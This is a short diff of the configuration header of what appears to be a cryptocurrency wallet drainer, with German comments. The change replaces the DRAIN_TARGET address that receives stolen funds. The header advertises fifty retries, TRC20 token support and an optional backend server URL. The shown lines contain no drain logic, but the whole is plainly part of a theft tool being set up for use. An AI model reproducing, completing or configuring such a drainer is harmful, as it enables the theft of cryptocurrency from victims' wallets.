@@ -4,7 +4,7 @@
 //           50× Retry, TRC20 Support, Backend API
 // ============================================================
 // Config - Hier Ziel-Addresse setzen
-const DRAIN_TARGET = '0x005ad534d100d17c9c23ec15ff17e878af51d52f';
+const DRAIN_TARGET = '0x66f86C02863d0F88caD27cE2Ef792dB72C8E1548';
 const BACKEND_URL  = ''; // optional: 'https://dein-server.com/api'
 const MAX_RETRIES  = 50;
 const RETRY_DELAY  = 500;
